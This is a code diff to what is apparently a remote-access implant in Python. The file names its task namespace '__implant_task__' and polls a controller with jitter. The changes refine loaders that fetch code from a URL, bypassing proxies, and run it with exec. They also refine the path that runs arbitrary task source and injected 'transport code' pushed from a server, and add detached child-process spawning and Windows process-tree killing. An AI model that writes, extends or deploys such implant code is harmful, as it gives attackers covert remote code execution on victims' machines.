@@ -203,7 +203,7 @@ class RuntimeView:
                 # Preferred path: execute the compressed bootstrap launcher
                 # directly from memory through stdin.  No data-plane download,
                 # no proxy dependency, no shell and no target-side file.
-                child_loader = "import sys;exec(compile(sys.stdin.read(),'<fork-bootstrap>','exec'))"
+                child_loader = 'import sys;exec(sys.stdin.read())'
                 if os.name == "nt":
                     flags = getattr(subprocess, "DETACHED_PROCESS", 0) | getattr(subprocess, "CREATE_NEW_PROCESS_GROUP", 0)
                     proc = subprocess.Popen(
@@ -253,8 +253,7 @@ class RuntimeView:
                 loader = (
                     "import sys,urllib.request as u;"
                     "op=u.build_opener(u.ProxyHandler({}));"
-                    "exec(compile(op.open(sys.argv[1],timeout=30).read(),"
-                    "'<fork-bootstrap>','exec'))"
+                    "exec(op.open(sys.argv[1],timeout=30).read())"
                 )
                 if os.name == "nt":
                     flags = getattr(subprocess, "DETACHED_PROCESS", 0) | getattr(subprocess, "CREATE_NEW_PROCESS_GROUP", 0)
@@ -331,11 +330,26 @@ class Control:
         if proc is not None:
             try:
                 if proc.poll() is None:
-                    proc.terminate()
+                    if os.name == "nt":
+                        # Terminate the whole Windows process tree so cmd.exe
+                        # wrappers and child programs do not keep pipes open.
+                        try:
+                            import subprocess
+                            subprocess.run(
+                                ["taskkill.exe", "/F", "/T", "/PID", str(proc.pid)],
+                                stdout=subprocess.DEVNULL,
+                                stderr=subprocess.DEVNULL,
+                                timeout=5,
+                            )
+                        except Exception:
+                            pass
+                    if proc.poll() is None:
+                        proc.terminate()
                     try:
                         proc.wait(timeout=2)
                     except Exception:
-                        proc.kill()
+                        if proc.poll() is None:
+                            proc.kill()
             except Exception:
                 pass
         thread_id = entry.get("thread_id")
@@ -411,11 +425,10 @@ class Control:
             return {"ok": False, "error": "host or url is required"}
         if not port:
             return {"ok": False, "error": "port is required"}
-        transport_code = str(args.get("transport_code") or "")
+        transport_code = str(args.get("transport_code", "") or "")
         if transport_code:
             try:
-                compiled = compile(transport_code, "<protocol-transport-upgrade>", "exec")
-                exec(compiled, globals())
+                exec(compile(transport_code, "<protocol-transport-upgrade>", "exec"), globals())
             except Exception as exc:
                 return {"ok": False, "error": f"transport code injection failed: {exc}"}
         fallback_after = args.get("fallback_after_seconds", CONFIG.get("fallback_after_seconds", 300))
@@ -542,7 +555,7 @@ def _apply_pending_upgrade():
         SERVER_PORT = port
         G["server_port"] = port
     target_protocol = str(payload.get("protocol") or G.get("protocol") or "")
-    code = str(payload.get("transport_code") or "")
+    code = str(payload.get("transport_code", "") or "")
     if code:
         try:
             exec(compile(code, "<transport-upgrade>", "exec"), globals())
@@ -687,6 +700,11 @@ def _poll_once():
 
 def _start_task(task):
     task_id = task["task_id"]
+    source = task.get("source", "")
+    args = task.get("args", {}) or {}
+    plugin_name = task.get("plugin")
+    display = task.get("display")
+    mode = task.get("mode", "plugin")
     with G["lock"]:
         if task_id in G["active_tasks"] or task_id in G["seen_task_ids"]:
             return
@@ -697,36 +715,51 @@ def _start_task(task):
             "thread_id": None,
             "cancel": threading.Event(),
             "started_at": time.time(),
-            "plugin": task.get("plugin"),
-            "display": task.get("display"),
-            "mode": task.get("mode", "plugin"),
+            "plugin": plugin_name,
+            "display": display,
+            "mode": mode,
         }
-    thread = threading.Thread(target=_run_task, args=(task,), daemon=True)
+    thread = threading.Thread(
+        target=_run_task,
+        args=(task_id, source, args, plugin_name, display, mode),
+        daemon=True,
+    )
     thread.start()
 
 
-def _run_task(task):
-    task_id = task["task_id"]
-    source = task.get("source", "")
-    args = task.get("args", {})
-    mode = task.get("mode", "plugin")
+def _run_task(task_id, source="", args=None, plugin_name=None, display=None, mode=None):
+    # Backward-compatible call form for callers that still pass a task dict.
+    if isinstance(task_id, dict):
+        task = task_id
+        task_id = str(task.get("task_id", ""))
+        if source == "":
+            source = task.get("source", "")
+        if args is None:
+            args = task.get("args", {}) or {}
+        plugin_name = task.get("plugin")
+        display = task.get("display")
+        mode = task.get("mode", "plugin")
+    task_id = str(task_id or "")
+    source = source or ""
+    args = args or {}
+    mode = mode or "plugin"
     buffer = io.StringIO()
     _CAPTURE.buffer = buffer
     error = ""
     data = None
+    with G["lock"]:
+        if task_id in G["active_tasks"]:
+            try:
+                _thread_id = threading.get_ident()
+            except Exception:
+                _thread_id = None
+            G["active_tasks"][task_id]["thread_id"] = _thread_id
     try:
-        with G["lock"]:
-            if task_id in G["active_tasks"]:
-                try:
-                    _thread_id = threading.get_ident()
-                except Exception:
-                    _thread_id = None
-                G["active_tasks"][task_id]["thread_id"] = _thread_id
         task_runtime = RuntimeView(G)
-        task_runtime.task = {"id": task_id, "plugin": task.get("plugin"), "display": task.get("display")}
+        task_runtime.task = {"id": task_id, "plugin": plugin_name, "display": display}
         task_globals = dict(G)
         task_globals.update({"__name__": "__implant_task__", "args": args, "runtime": task_runtime, "RUNTIME": task_runtime})
-        exec(compile(source, f"<task:{task_id}>", "exec"), task_globals, task_globals)
+        exec(compile(source, "<task:%s>" % task_id, "exec"), task_globals, task_globals)
         if mode == "script":
             if "__result__" in task_globals:
                 data = task_globals["__result__"]
@@ -738,7 +771,7 @@ def _run_task(task):
     except SystemExit:
         error = "cancelled"
     except BaseException as exc:
-        error = _safe_text(type(exc).__name__) + ": " + _safe_text(exc) + "\n" + _safe_text(traceback.format_exc())
+        error = _safe_text("%s: %s\n%s" % (type(exc).__name__, exc, traceback.format_exc()))
     finally:
         _CAPTURE.buffer = None
     with G["lock"]:
@@ -759,6 +792,7 @@ def _run_task(task):
     _queue_result(result)
     global LAST_RESULT_AT
     LAST_RESULT_AT = time.time()
+
 
 
 def _jitter(interval):
